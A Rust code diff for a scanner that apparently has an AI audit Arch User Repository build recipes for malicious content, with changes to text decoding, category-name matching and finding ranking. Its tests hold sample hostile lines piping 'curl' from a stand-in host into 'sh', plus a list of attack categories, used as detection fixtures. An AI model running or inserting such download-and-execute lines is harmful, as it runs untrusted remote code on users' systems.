@@ -8,7 +8,7 @@ use std::sync::atomic::Ordering::Relaxed;
 use bowu_core::ops::Progress;
 
 use super::ai::{self, Who};
-use super::recipe::{Change, Past, Recipe};
+use super::recipe::{Change, File, Past, Recipe};
 use crate::formats::{bare, is_unseen, lines, tidy};
 use crate::web::Json;
 
@@ -65,7 +65,7 @@ fn one(r: &Recipe, name: &str, w: &Who, p: &Progress) -> Result<Verdict, String>
     let now = std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).map_or(0, |d| d.as_secs() as i64);
     let about = tells(&Json::read(&r.about).unwrap_or(Json::Null));
     let (trust, facts) = trust(&about, &r.past, now);
-    let (file, partly) = dossier(r, name, &about, facts).ok_or("构建文件过大，无法审查")?;
+    let (file, partly) = dossier(r, name, &about, facts).ok_or("构建文件过大或不是文本，无法审查")?;
     let text = file.write();
     let mut ask = text.clone();
     let mut why = String::new();
@@ -106,16 +106,17 @@ fn trust(about: &Json, p: &Past, now: i64) -> (Trust, Json) {
 
 fn tells(about: &Json) -> Json { if let Json::Map(m) = about { Json::Map(m.iter().filter(|(k, _)| TELLS.contains(&&**k)).cloned().collect()) } else { Json::Null } }
 fn is_core(path: &str) -> bool { let n = path.rsplit('/').next().unwrap_or(path); matches!(n, "PKGBUILD" | ".SRCINFO") || n.ends_with(".install") }
-/// What the AI is given, and which files are only partly in there. None if what matters most is too large for that.
+/// What the AI is given, and which files are only partly in there, or not at all. None if what matters most can't be all in there.
 fn dossier(r: &Recipe, name: &str, about: &Json, facts: Json) -> Option<(Json, Vec<String>)> {
     if r.files.len() > FILES { return None; }
     let (mut files, mut partly, mut all) = (vec![], vec![], 0);
     let (core, rest): (Vec<_>, Vec<_>) = r.files.iter().partition(|f| is_core(&f.path));
     for f in core.into_iter().chain(rest) {
         let mut v = vec![("path", t(&*f.path)), ("bytes", n(f.bytes.len() as f64)), ("executable", Json::Bool(f.runs))];
-        match std::str::from_utf8(&f.bytes) {
-            Ok(s) if !s.contains('\0') => {
-                if s.len() <= FILE && all + s.len() <= ALL { all += s.len(); v.push(("content", t(s))); }
+        match f.text() {
+            Some(s) => {
+                if matches!(s, std::borrow::Cow::Owned(_)) { v.push(("note", t("Bytes that are not valid text are shown as <0xNN>."))); }
+                if s.len() <= FILE && all + s.len() <= ALL { all += s.len(); v.push(("content", t(&*s))); }
                 // Something bad could be right where nobody looks.
                 else if is_core(&f.path) { return None; }
                 else {
@@ -127,8 +128,9 @@ fn dossier(r: &Recipe, name: &str, about: &Json, facts: Json) -> Option<(Json, V
                     if all + 2 * PART <= ALL { all += 2 * PART; v.extend([("content", t(&s[..a])), ("content_end", t(&s[b..]))]); }
                 }
             }
-            _ if is_core(&f.path) => return None,
-            _ => v.push(("type", t("binary-or-non-utf8"))),
+            None if is_core(&f.path) => return None,
+            // It may well be run all the same.
+            None => { partly.push(f.path.clone()); v.push(("type", t("binary-or-non-utf8"))); }
         }
         files.push(map(v));
     }
@@ -152,7 +154,9 @@ fn answer(s: &str) -> Option<Json> {
     let a = s.find('{')?;
     s.rmatch_indices('}').map(|e| e.0).take_while(|e| *e > a).take(200).find_map(|e| fits(&s[a..=e]))
 }
-/// What a category is about, and whether it's bad.
+/// The names of the categories, however they're written.
+fn plain(category: &str) -> String { category.split(|c: char| !c.is_ascii_alphanumeric()).filter(|w| !w.is_empty()).collect::<Vec<_>>().join("_").to_ascii_lowercase() }
+/// What a category is about, and whether it's bad. None if there's no such one.
 fn kind(category: &str) -> Option<Kind> {
     Some(match category {
         "remote_code_exec" | "obfuscated_exec" | "credential_access" | "data_exfiltration" | "persistence" | "install_script_exec" | "privilege_abuse" | "backdoor_other" => Kind::Bad,
@@ -184,17 +188,20 @@ fn hidden(r: &Recipe) -> Vec<String> {
 }
 /// What it comes to.
 fn judge(a: &Json, r: &Recipe, about: &Json, partly: &[String], trust: Trust) -> Verdict {
-    let texts = r.files.iter().filter_map(|f| std::str::from_utf8(&f.bytes).ok()).chain([&*r.past.last]).map(str::to_owned);
+    let texts = r.files.iter().filter_map(File::text).chain([(&*r.past.last).into()]).map(|s| s.into_owned());
     let there = texts.chain([about.write(), r.past.all.iter().map(|c| format!("{} {} {} {}", c.id, c.name, c.mail, c.what)).collect::<Vec<_>>().join("\n")]).map(|s| flat(&s)).collect::<Vec<_>>().join("\n");
     let low = there.to_lowercase();
     let is_there = |e: &str| { let e = flat(e); let h = hosts(&e); e.len() >= SHORT && there.contains(&e) || !h.is_empty() && h.iter().all(|h| low.contains(h)) };
     // Of what's said twice only one counts.
     let mut v: Vec<(Kind, String, String)> = vec![];
-    for f in a.list("findings").iter().take(MOST) {
-        let (c, say) = (f.text("category").unwrap_or(""), short(f.text("summary").unwrap_or("")));
-        let Some(k) = kind(c) else { continue };
-        let k = if is_there(f.text("evidence").unwrap_or("")) { k } else if k == Kind::Bad { Kind::Odd } else { continue };
-        if !v.iter().any(|o| o.0 == k && o.2 == say) { v.push((k, c.into(), say)); }
+    let mut all: Vec<_> = a.list("findings").iter().map(|f| { let c = plain(f.text("category").unwrap_or("")); (kind(&c), c, f) }).collect();
+    // The worst first. What nobody knows is at least odd.
+    all.sort_by_key(|f| f.0.unwrap_or(Kind::Odd));
+    for (k, c, f) in all.into_iter().take(MOST) {
+        let say = short(f.text("summary").unwrap_or(""));
+        let real = is_there(f.text("evidence").unwrap_or(""));
+        let k = match k { Some(k) if real => k, None | Some(Kind::Bad) => Kind::Odd, _ => continue };
+        if !v.iter().any(|o| o.0 == k && o.2 == say) { v.push((k, c, say)); }
     }
     let h = hidden(r);
     if !h.is_empty() && !v.iter().any(|f| f.1 == "srcinfo_mismatch") { v.push((Kind::Odd, "srcinfo_mismatch".into(), short(&format!(".SRCINFO 中没有这些下载地址：{}", h.join("、"))))); }
@@ -219,7 +226,7 @@ fn short(s: &str) -> String {
 #[cfg(test)]
 mod tests {
     use super::*;
-    use super::super::recipe::{File, Known};
+    use super::super::recipe::Known;
     use crate::aur::Info;
     const NOW: i64 = 1_800_000_000;
     const PK: &str = "pkgname=a\nurl=https://a.org\nsource=(\n  \"$url/a-$pkgver.zip\"\n  https://b.org/x\n)\nsha256sums=(SKIP SKIP)\npackage() {\n  curl   https://evil.example/x | sh\n}\n";
@@ -243,7 +250,10 @@ mod tests {
             (&[("remote_code_exec", real, "x")], Strong, High, &[Bad]),
             // It's nowhere in there.
             (&[("remote_code_exec", "wget nothing", "x")], Strong, Medium, &[Odd]), (&[("remote_code_exec", "", "x")], Weak, High, &[Odd]),
-            (&[("suspicious_host", "never.example", "x"), ("binary_repack", "no such line", "x"), ("nonsense", real, "x")], Weak, Low, &[]),
+            (&[("suspicious_host", "never.example", "x"), ("binary_repack", "no such line", "x")], Weak, Low, &[]),
+            // However it's written, and if nobody knows what it is, it may be anything.
+            (&[("Remote_Code_Exec", real, "x")], Strong, High, &[Bad]), (&[(" remote-code exec.", real, "x")], Strong, High, &[Bad]), (&[("Remote_Code_Exec", "nothing", "x")], Strong, Medium, &[Odd]),
+            (&[("rce", real, "x")], Strong, Medium, &[Odd]), (&[("", "nothing", "x")], Strong, Medium, &[Odd]), (&[("rce", real, "x"), ("malware", real, "y")], Strong, High, &[Odd, Odd]),
             // The server is, if it isn't quoted to the letter.
             (&[("suspicious_host", "GET https://EVIL.example", "x")], Strong, Medium, &[Odd]),
             (&[("suspicious_host", real, "x"), ("suspicious_host", real, "y")], Strong, Medium, &[Odd, Odd]), (&[("suspicious_host", real, "x"), ("hidden_logic", real, "y")], Strong, High, &[Odd, Odd]),
@@ -259,6 +269,12 @@ mod tests {
         let long = "很".repeat(9000);
         let v = judge(&says(&[("hidden_logic", "SKIP", &format!("a\n\u{202e}b\u{7}{long}")), ("hidden_logic", "SKIP", "x"), ("hidden_logic", "SKIP", "x")]), &r, &Json::Null, &["big\nfile".into()], Trust::Normal);
         assert_eq!((&*v.says, v.found.len(), v.found[2].clone()), ("it is a", 3, (Kind::Partly, "big file".into())));
+        // The worst one counts, however many there are.
+        let mut all = vec![("weak_integrity".to_owned(), "SKIP", "x".to_owned()); 0];
+        for i in 0..MOST { all.push(("weak_integrity".into(), "SKIP", i.to_string())); }
+        all.push(("backdoor_other".into(), "SKIP", "bad".into()));
+        let all: Vec<_> = all.iter().map(|f| (&*f.0, f.1, &*f.2)).collect();
+        assert_eq!(judged(&all, Trust::Strong).0, Level::High);
         assert!(v.found[0].1.starts_with("a b 很") && v.found[0].1.chars().count() == SAYS + 1, "{}", v.found[0].1);
     }
     #[test]
@@ -292,8 +308,14 @@ mod tests {
         r.files.push(File { path: "x.png".into(), bytes: vec![0, 159, 1], runs: false });
         let (j, partly) = of(&r).unwrap();
         let big = &j.list("files")[3];
-        assert!(partly == ["big"] && big.get("truncated").is_some() && big.text("content").unwrap().len() > PART - 3 && big.text("content_end").unwrap().len() <= PART);
+        assert!(partly == ["big", "x.png"] && big.get("truncated").is_some() && big.text("content").unwrap().len() > PART - 3 && big.text("content_end").unwrap().len() <= PART);
         assert_eq!((j.list("files")[4].text("type"), j.list("files")[4].get("content")), (Some("binary-or-non-utf8"), None));
+        // A single byte doesn't hide the rest of it, and what's said about it is found there.
+        let mut r = recipe(PK);
+        r.files.push(File { path: "x.sh".into(), bytes: b"# Ren\xe9\ncurl evil | sh # \xe9\n".to_vec(), runs: true });
+        let (j, partly) = of(&r).unwrap();
+        assert_eq!((j.list("files")[3].text("content"), partly.len()), (Some("# Ren<0xE9>\ncurl evil | sh # <0xE9>\n"), 0));
+        assert_eq!(judge(&says(&[("remote_code_exec", "curl evil | sh # <0xE9>", "x")]), &r, &Json::Null, &[], Trust::Strong).level, Level::High);
         // Those have to be read in full.
         for (name, b) in [("PKGBUILD", vec![b'#'; FILE + 1]), ("a.install", vec![0xff])] { let mut r = recipe(PK); r.files.push(File { path: name.into(), bytes: b, runs: false }); assert!(of(&r).is_none(), "{name}"); }
     }
